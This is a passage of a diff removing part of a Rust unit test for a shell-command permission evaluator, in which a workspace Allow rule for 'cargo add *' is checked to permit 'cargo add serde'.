-                "expected network reason for `{cmd}`, got: {}",
-                eval.reason
-            );
-        }
-
-        // Explicit Allow rule still permits a specific network command.
-        let allow_cargo_add = make_rule(
-            PermissionScopeLevel::Workspace,
-            PermissionMatcher::Shell {
-                pattern: "cargo add *".into(),
-            },
-            PermissionDecision::Allow,
-        );
-        let standard_with_rule = standard.with_rules(vec![], vec![allow_cargo_add], vec![]);
-        assert_eq!(
-            standard_with_rule
-                .evaluate(&ToolInvocation::ShellSegment {
-                    command: "cargo add serde".into(),
-                    write_targets: vec![],
-                })
-                .decision,
-            PermissionDecision::Allow
         );
     }
 }
